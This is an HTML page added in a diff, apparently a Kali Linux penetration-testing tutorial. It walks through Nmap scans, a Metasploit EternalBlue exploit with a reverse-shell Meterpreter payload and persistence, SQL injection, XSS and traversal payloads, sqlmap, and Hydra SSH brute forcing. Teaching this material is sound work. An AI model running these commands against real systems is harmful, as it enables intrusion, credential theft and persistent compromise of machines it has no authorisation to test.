@@ -1,0 +1,550 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Kali Linux Tutorial - USA Hunter</title>
+    
+    <!-- Bootstrap 5 CDN -->
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
+    
+    <!-- Font Awesome for icons -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    
+    <!-- Custom CSS -->
+    <link rel="stylesheet" href="css/style.css">
+    
+    <!-- Google Fonts -->
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Roboto:wght@300;400;500;700&display=swap" rel="stylesheet">
+    
+    <!-- Prism.js for syntax highlighting -->
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism-tomorrow.min.css" rel="stylesheet">
+</head>
+<body>
+    <!-- Navigation -->
+    <nav class="navbar navbar-expand-lg navbar-dark fixed-top">
+        <div class="container">
+            <a class="navbar-brand" href="index.html">
+                <i class="fas fa-dragon me-2"></i>USA Hunter
+            </a>
+            <button class="navbar-toggler" type="button" data-bs-toggle="collapse" data-bs-target="#navbarNav">
+                <span class="navbar-toggler-icon"></span>
+            </button>
+            <div class="collapse navbar-collapse" id="navbarNav">
+                <ul class="navbar-nav ms-auto">
+                    <li class="nav-item">
+                        <a class="nav-link" href="index.html">Home</a>
+                    </li>
+                    <li class="nav-item dropdown">
+                        <a class="nav-link dropdown-toggle active" href="#" id="coursesDropdown" role="button" data-bs-toggle="dropdown">
+                            Tutorials
+                        </a>
+                        <ul class="dropdown-menu">
+                            <li><a class="dropdown-item" href="networking-tutorial.html">Networking Tutorial</a></li>
+                            <li><a class="dropdown-item" href="python-tutorial.html">Python Tutorial</a></li>
+                            <li><a class="dropdown-item active" href="kali-tutorial.html">Kali Linux Tutorial</a></li>
+                            <li><a class="dropdown-item" href="pentest-tutorial.html">Penetration Testing Tutorial</a></li>
+                        </ul>
+                    </li>
+                    <li class="nav-item">
+                        <a class="nav-link" href="about.html">About</a>
+                    </li>
+                    <li class="nav-item">
+                        <a class="nav-link" href="contact.html">Contact</a>
+                    </li>
+                </ul>
+            </div>
+        </div>
+    </nav>
+
+    <!-- Tutorial Layout -->
+    <div class="tutorial-layout">
+        <div class="container-fluid">
+            <div class="row">
+                <!-- Sidebar -->
+                <div class="col-lg-3 tutorial-sidebar">
+                    <div class="sidebar-content">
+                        <h5><i class="fab fa-linux me-2"></i>Kali Linux Tutorial</h5>
+                        <ul class="tutorial-nav">
+                            <li><a href="#introduction" class="active">Introduction</a></li>
+                            <li><a href="#installation">Installation</a></li>
+                            <li><a href="#basic-commands">Basic Commands</a></li>
+                            <li><a href="#nmap">Nmap Scanner</a></li>
+                            <li><a href="#metasploit">Metasploit Framework</a></li>
+                            <li><a href="#burp-suite">Burp Suite</a></li>
+                            <li><a href="#wireshark">Wireshark</a></li>
+                            <li><a href="#john-ripper">John the Ripper</a></li>
+                            <li><a href="#aircrack-ng">Aircrack-ng</a></li>
+                            <li><a href="#sqlmap">SQLMap</a></li>
+                            <li><a href="#social-engineering">Social Engineering Toolkit</a></li>
+                            <li><a href="#custom-tools">Custom Tools</a></li>
+                            <li><a href="#exercises">Practice Labs</a></li>
+                        </ul>
+                    </div>
+                </div>
+
+                <!-- Main Content -->
+                <div class="col-lg-9 tutorial-content">
+                    <div class="content-wrapper">
+                        <!-- Introduction Section -->
+                        <section id="introduction" class="tutorial-section">
+                            <h1>Kali Linux Complete Tutorial</h1>
+                            <p class="lead">Master Kali Linux and its powerful penetration testing tools. This comprehensive guide covers everything from installation to advanced tool usage.</p>
+                            
+                            <div class="info-box">
+                                <h4><i class="fas fa-info-circle text-primary"></i> What is Kali Linux?</h4>
+                                <p>Kali Linux is a Debian-based Linux distribution designed for digital forensics and penetration testing. It comes pre-installed with over 600 security tools.</p>
+                                <ul>
+                                    <li><strong>Free & Open Source:</strong> Completely free to use and modify</li>
+                                    <li><strong>Regular Updates:</strong> Constantly updated with latest tools</li>
+                                    <li><strong>Wide Hardware Support:</strong> Runs on various platforms</li>
+                                    <li><strong>Professional Grade:</strong> Used by security professionals worldwide</li>
+                                </ul>
+                            </div>
+
+                            <h2>Key Features</h2>
+                            <div class="row">
+                                <div class="col-md-6">
+                                    <h4>🔍 Information Gathering</h4>
+                                    <ul>
+                                        <li>Nmap - Network discovery</li>
+                                        <li>Recon-ng - Web reconnaissance</li>
+                                        <li>theHarvester - Email gathering</li>
+                                        <li>Maltego - Link analysis</li>
+                                    </ul>
+                                </div>
+                                <div class="col-md-6">
+                                    <h4>🎯 Vulnerability Assessment</h4>
+                                    <ul>
+                                        <li>OpenVAS - Vulnerability scanner</li>
+                                        <li>Nikto - Web server scanner</li>
+                                        <li>SQLMap - SQL injection tool</li>
+                                        <li>Wpscan - WordPress scanner</li>
+                                    </ul>
+                                </div>
+                            </div>
+                        </section>
+
+                        <!-- Installation Section -->
+                        <section id="installation" class="tutorial-section">
+                            <h2>Installing Kali Linux</h2>
+                            <p>There are several ways to install and run Kali Linux:</p>
+
+                            <h3>1. Virtual Machine (Recommended for Beginners)</h3>
+                            <div class="example-box">
+                                <h4><i class="fas fa-download text-success"></i> VirtualBox Installation</h4>
+                                <ol>
+                                    <li>Download VirtualBox from <code>virtualbox.org</code></li>
+                                    <li>Download Kali Linux VM image from <code>kali.org/get-kali</code></li>
+                                    <li>Import the VM image into VirtualBox</li>
+                                    <li>Allocate at least 2GB RAM and 20GB storage</li>
+                                    <li>Start the VM and login with default credentials</li>
+                                </ol>
+                                <p><strong>Default Login:</strong> Username: <code>kali</code>, Password: <code>kali</code></p>
+                            </div>
+
+                            <h3>2. Live USB Boot</h3>
+                            <div class="code-example">
+                                <h4><i class="fas fa-usb text-info"></i> Create Bootable USB</h4>
+                                <pre><code class="language-bash"># Linux/Mac - using dd command
+sudo dd if=kali-linux-2023.4-live-amd64.iso of=/dev/sdX bs=4M status=progress
+
+# Windows - use Rufus or Etcher
+# Download from rufus.ie or balena.io/etcher</code></pre>
+                            </div>
+
+                            <h3>3. WSL (Windows Subsystem for Linux)</h3>
+                            <div class="example-box">
+                                <h4><i class="fas fa-windows text-success"></i> Install on Windows</h4>
+                                <pre><code class="language-bash"># Enable WSL in PowerShell (as Administrator)
+wsl --install
+
+# Install Kali Linux from Microsoft Store
+# Or use command line:
+wsl --install -d kali-linux</code></pre>
+                            </div>
+                        </section>
+
+                        <!-- Basic Commands Section -->
+                        <section id="basic-commands" class="tutorial-section">
+                            <h2>Essential Kali Linux Commands</h2>
+                            <p>Master these fundamental commands before diving into security tools:</p>
+
+                            <h3>System Information</h3>
+                            <div class="code-example">
+                                <h4><i class="fas fa-terminal text-info"></i> System Commands</h4>
+                                <pre><code class="language-bash"># Check system information
+uname -a                    # System information
+whoami                      # Current user
+id                         # User ID and groups
+pwd                        # Current directory
+ls -la                     # List files with permissions
+df -h                      # Disk usage
+free -h                    # Memory usage
+ps aux                     # Running processes
+netstat -tulpn             # Network connections</code></pre>
+                            </div>
+
+                            <h3>File Operations</h3>
+                            <div class="code-example">
+                                <h4><i class="fas fa-file text-info"></i> File Management</h4>
+                                <pre><code class="language-bash"># Navigation and file operations
+cd /path/to/directory      # Change directory
+mkdir new_folder           # Create directory
+touch filename.txt         # Create empty file
+cp source destination      # Copy file
+mv old_name new_name       # Move/rename file
+rm filename               # Delete file
+rm -rf directory          # Delete directory recursively
+chmod +x script.sh        # Make file executable
+chown user:group file     # Change ownership</code></pre>
+                            </div>
+
+                            <h3>Network Commands</h3>
+                            <div class="code-example">
+                                <h4><i class="fas fa-network-wired text-info"></i> Network Utilities</h4>
+                                <pre><code class="language-bash"># Network information and testing
+ifconfig                   # Network interfaces (deprecated)
+ip addr show              # Network interfaces (modern)
+ip route show             # Routing table
+ping -c 4 google.com      # Ping with count
+traceroute google.com     # Trace route to destination
+dig google.com            # DNS lookup
+nslookup google.com       # DNS lookup (alternative)
+wget http://example.com   # Download file
+curl -I http://example.com # HTTP headers</code></pre>
+                            </div>
+                        </section>
+
+                        <!-- Nmap Section -->
+                        <section id="nmap" class="tutorial-section">
+                            <h2>Nmap - Network Mapper</h2>
+                            <p>Nmap is the most important tool for network discovery and security auditing.</p>
+
+                            <h3>Basic Scanning</h3>
+                            <div class="code-example">
+                                <h4><i class="fas fa-search text-info"></i> Basic Nmap Commands</h4>
+                                <pre><code class="language-bash"># Basic host discovery
+nmap 192.168.1.1                    # Scan single host
+nmap 192.168.1.1-254               # Scan IP range
+nmap 192.168.1.0/24                # Scan subnet
+nmap -sn 192.168.1.0/24            # Ping scan (no port scan)
+
+# Port scanning
+nmap -p 80 192.168.1.1             # Scan specific port
+nmap -p 1-1000 192.168.1.1         # Scan port range
+nmap -p- 192.168.1.1               # Scan all ports
+nmap --top-ports 1000 192.168.1.1  # Scan top 1000 ports</code></pre>
+                            </div>
+
+                            <h3>Advanced Scanning Techniques</h3>
+                            <div class="code-example">
+                                <h4><i class="fas fa-crosshairs text-info"></i> Advanced Nmap Scans</h4>
+                                <pre><code class="language-bash"># Stealth scanning
+nmap -sS 192.168.1.1               # SYN stealth scan
+nmap -sF 192.168.1.1               # FIN scan
+nmap -sN 192.168.1.1               # Null scan
+nmap -sX 192.168.1.1               # Xmas scan
+
+# Service and OS detection
+nmap -sV 192.168.1.1               # Service version detection
+nmap -O 192.168.1.1                # OS detection
+nmap -A 192.168.1.1                # Aggressive scan (OS, version, scripts)
+
+# Timing and performance
+nmap -T4 192.168.1.1               # Faster timing template
+nmap -T1 192.168.1.1               # Slower (stealthy) timing</code></pre>
+                            </div>
+
+                            <h3>Nmap Scripting Engine (NSE)</h3>
+                            <div class="code-example">
+                                <h4><i class="fas fa-code text-info"></i> NSE Scripts</h4>
+                                <pre><code class="language-bash"># Vulnerability scanning
+nmap --script vuln 192.168.1.1              # Run vulnerability scripts
+nmap --script smb-vuln* 192.168.1.1         # SMB vulnerability scripts
+nmap --script http-vuln* 192.168.1.1        # HTTP vulnerability scripts
+
+# Information gathering
+nmap --script banner 192.168.1.1            # Banner grabbing
+nmap --script http-title 192.168.1.1        # Get HTTP titles
+nmap --script dns-brute domain.com          # DNS brute force
+
+# Authentication testing
+nmap --script ftp-brute 192.168.1.1         # FTP brute force
+nmap --script ssh-brute 192.168.1.1         # SSH brute force</code></pre>
+                            </div>
+
+                            <div class="tip-box">
+                                <h4><i class="fas fa-lightbulb text-warning"></i> Nmap Pro Tips</h4>
+                                <ul>
+                                    <li>Always use <code>-oA filename</code> to save results in all formats</li>
+                                    <li>Use <code>--reason</code> to see why ports are marked as open/closed</li>
+                                    <li>Combine <code>-v</code> for verbose output to see progress</li>
+                                    <li>Use <code>--packet-trace</code> for detailed packet information</li>
+                                </ul>
+                            </div>
+                        </section>
+
+                        <!-- Metasploit Section -->
+                        <section id="metasploit" class="tutorial-section">
+                            <h2>Metasploit Framework</h2>
+                            <p>Metasploit is the world's most used penetration testing framework.</p>
+
+                            <h3>Getting Started</h3>
+                            <div class="code-example">
+                                <h4><i class="fas fa-rocket text-info"></i> Starting Metasploit</h4>
+                                <pre><code class="language-bash"># Start PostgreSQL database
+sudo systemctl start postgresql
+
+# Initialize Metasploit database
+sudo msfdb init
+
+# Start Metasploit console
+msfconsole
+
+# Check database connection
+msf6 > db_status</code></pre>
+                            </div>
+
+                            <h3>Basic Commands</h3>
+                            <div class="code-example">
+                                <h4><i class="fas fa-terminal text-info"></i> Metasploit Console Commands</h4>
+                                <pre><code class="language-bash"># Search for exploits
+msf6 > search windows smb
+msf6 > search type:exploit platform:linux
+
+# Use an exploit
+msf6 > use exploit/windows/smb/ms17_010_eternalblue
+
+# Show exploit information
+msf6 exploit(windows/smb/ms17_010_eternalblue) > info
+msf6 exploit(windows/smb/ms17_010_eternalblue) > show options
+
+# Set target and payload
+msf6 exploit(windows/smb/ms17_010_eternalblue) > set RHOSTS 192.168.1.100
+msf6 exploit(windows/smb/ms17_010_eternalblue) > set payload windows/x64/meterpreter/reverse_tcp
+msf6 exploit(windows/smb/ms17_010_eternalblue) > set LHOST 192.168.1.50
+
+# Run the exploit
+msf6 exploit(windows/smb/ms17_010_eternalblue) > exploit</code></pre>
+                            </div>
+
+                            <h3>Meterpreter Commands</h3>
+                            <div class="code-example">
+                                <h4><i class="fas fa-user-secret text-info"></i> Post-Exploitation with Meterpreter</h4>
+                                <pre><code class="language-bash"># System information
+meterpreter > sysinfo
+meterpreter > getuid
+meterpreter > ps
+
+# File system operations
+meterpreter > pwd
+meterpreter > ls
+meterpreter > cd C:\\Users
+meterpreter > download file.txt
+meterpreter > upload tool.exe
+
+# Network operations
+meterpreter > ipconfig
+meterpreter > route
+meterpreter > portfwd add -l 8080 -p 80 -r 192.168.1.100
+
+# Privilege escalation
+meterpreter > getsystem
+meterpreter > getprivs
+
+# Persistence
+meterpreter > run persistence -S -U -X -i 60 -p 4444 -r 192.168.1.50</code></pre>
+                            </div>
+                        </section>
+
+                        <!-- Burp Suite Section -->
+                        <section id="burp-suite" class="tutorial-section">
+                            <h2>Burp Suite - Web Application Testing</h2>
+                            <p>Burp Suite is the leading toolkit for web application security testing.</p>
+
+                            <h3>Setting Up Burp Suite</h3>
+                            <div class="example-box">
+                                <h4><i class="fas fa-cog text-success"></i> Initial Setup</h4>
+                                <ol>
+                                    <li>Start Burp Suite: <code>burpsuite</code></li>
+                                    <li>Create temporary project or use existing</li>
+                                    <li>Configure browser proxy settings:
+                                        <ul>
+                                            <li>Proxy: 127.0.0.1</li>
+                                            <li>Port: 8080</li>
+                                        </ul>
+                                    </li>
+                                    <li>Install Burp CA certificate in browser</li>
+                                    <li>Enable intercept in Proxy tab</li>
+                                </ol>
+                            </div>
+
+                            <h3>Key Features</h3>
+                            <div class="info-box">
+                                <h4><i class="fas fa-tools text-primary"></i> Burp Suite Tools</h4>
+                                <ul>
+                                    <li><strong>Proxy:</strong> Intercept and modify HTTP/HTTPS traffic</li>
+                                    <li><strong>Scanner:</strong> Automated vulnerability scanning</li>
+                                    <li><strong>Intruder:</strong> Automated attacks (brute force, fuzzing)</li>
+                                    <li><strong>Repeater:</strong> Manual request modification and testing</li>
+                                    <li><strong>Sequencer:</strong> Analyze randomness of tokens</li>
+                                    <li><strong>Decoder:</strong> Encode/decode data</li>
+                                </ul>
+                            </div>
+
+                            <h3>Common Testing Workflow</h3>
+                            <div class="code-example">
+                                <h4><i class="fas fa-list-ol text-info"></i> Web App Testing Process</h4>
+                                <pre><code class="language-bash"># 1. Map the application
+# Browse through all functionality while Burp proxy is active
+# Check Target > Site map for discovered content
+
+# 2. Analyze requests in HTTP history
+# Look for interesting parameters, headers, cookies
+
+# 3. Test for common vulnerabilities
+# SQL Injection: ' OR 1=1--
+# XSS: &lt;script&gt;alert('XSS')&lt;/script&gt;
+# Directory traversal: ../../../etc/passwd
+
+# 4. Use Intruder for automated testing
+# Select payload positions with § markers
+# Choose attack type (Sniper, Battering ram, Pitchfork, Cluster bomb)
+# Load wordlists and run attack
+
+# 5. Analyze responses
+# Look for error messages, different response lengths, status codes</code></pre>
+                            </div>
+                        </section>
+
+                        <!-- Practice Exercises -->
+                        <section id="exercises" class="tutorial-section">
+                            <h2>Practice Labs</h2>
+                            <p>Apply your Kali Linux skills with these hands-on exercises:</p>
+
+                            <div class="exercise-box">
+                                <h4><i class="fas fa-tasks text-primary"></i> Lab 1: Network Reconnaissance</h4>
+                                <p><strong>Objective:</strong> Discover and map a target network</p>
+                                <pre><code class="language-bash"># Step 1: Discover live hosts
+nmap -sn 192.168.1.0/24
+
+# Step 2: Port scan discovered hosts
+nmap -sS -O -sV -oA network_scan 192.168.1.1-20
+
+# Step 3: Run vulnerability scripts
+nmap --script vuln 192.168.1.10
+
+# Step 4: Analyze results
+cat network_scan.nmap | grep -E "(open|filtered)"</code></pre>
+                                <p><strong>Expected Results:</strong> Complete network map with services and potential vulnerabilities</p>
+                            </div>
+
+                            <div class="exercise-box">
+                                <h4><i class="fas fa-tasks text-primary"></i> Lab 2: Web Application Testing</h4>
+                                <p><strong>Objective:</strong> Test a web application for vulnerabilities</p>
+                                <pre><code class="language-bash"># Step 1: Directory enumeration
+dirb http://target.com /usr/share/wordlists/dirb/common.txt
+
+# Step 2: Technology detection
+whatweb http://target.com
+
+# Step 3: SQL injection testing
+sqlmap -u "http://target.com/login.php?id=1" --dbs
+
+# Step 4: XSS testing with Burp Suite
+# Intercept requests and test parameters with XSS payloads</code></pre>
+                                <p><strong>Challenge:</strong> Document all findings and create a professional report</p>
+                            </div>
+
+                            <div class="exercise-box">
+                                <h4><i class="fas fa-tasks text-primary"></i> Lab 3: Password Attacks</h4>
+                                <p><strong>Objective:</strong> Crack passwords using various techniques</p>
+                                <pre><code class="language-bash"># Step 1: Create password hashes
+echo -n "password123" | md5sum
+echo -n "admin" | sha256sum
+
+# Step 2: Dictionary attack with John the Ripper
+john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt
+
+# Step 3: Brute force SSH
+hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://192.168.1.100
+
+# Step 4: Generate custom wordlist
+crunch 6 8 -t admin@@@ -o custom_passwords.txt</code></pre>
+                                <p><strong>Learning Goal:</strong> Understand different password attack methods and countermeasures</p>
+                            </div>
+                        </section>
+
+                        <!-- Navigation -->
+                        <div class="tutorial-navigation">
+                            <div class="nav-buttons">
+                                <a href="python-tutorial.html" class="btn btn-outline-primary">
+                                    <i class="fas fa-arrow-left me-2"></i>Previous: Python
+                                </a>
+                                <a href="pentest-tutorial.html" class="btn btn-primary">
+                                    Next: Penetration Testing<i class="fas fa-arrow-right ms-2"></i>
+                                </a>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Footer -->
+    <footer class="footer">
+        <div class="container">
+            <div class="row">
+                <div class="col-lg-4">
+                    <div class="footer-content">
+                        <h5><i class="fas fa-dragon me-2"></i>USA Hunter</h5>
+                        <p>Professional ethical hacking education platform dedicated to building cybersecurity expertise.</p>
+                    </div>
+                </div>
+                <div class="col-lg-4">
+                    <div class="footer-content">
+                        <h5>Contact Info</h5>
+                        <div class="contact-item">
+                            <i class="fas fa-user"></i>
+                            <span>Abid Mehmood</span>
+                        </div>
+                        <div class="contact-item">
+                            <i class="fas fa-envelope"></i>
+                            <span>abidbusiness@gmail.com</span>
+                        </div>
+                        <div class="contact-item">
+                            <i class="fas fa-phone"></i>
+                            <span>+92 302 9382306</span>
+                        </div>
+                    </div>
+                </div>
+                <div class="col-lg-4">
+                    <div class="footer-content">
+                        <h5>Quick Links</h5>
+                        <ul class="footer-links">
+                            <li><a href="index.html">Home</a></li>
+                            <li><a href="about.html">About</a></li>
+                            <li><a href="contact.html">Contact</a></li>
+                        </ul>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </footer>
+
+    <!-- Bootstrap JS -->
+    <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js"></script>
+    
+    <!-- jQuery -->
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    
+    <!-- Prism.js for syntax highlighting -->
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/components/prism-core.min.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/plugins/autoloader/prism-autoloader.min.js"></script>
+    
+    <!-- Custom JS -->
+    <script src="js/script.js"></script>
+</body>
+</html>
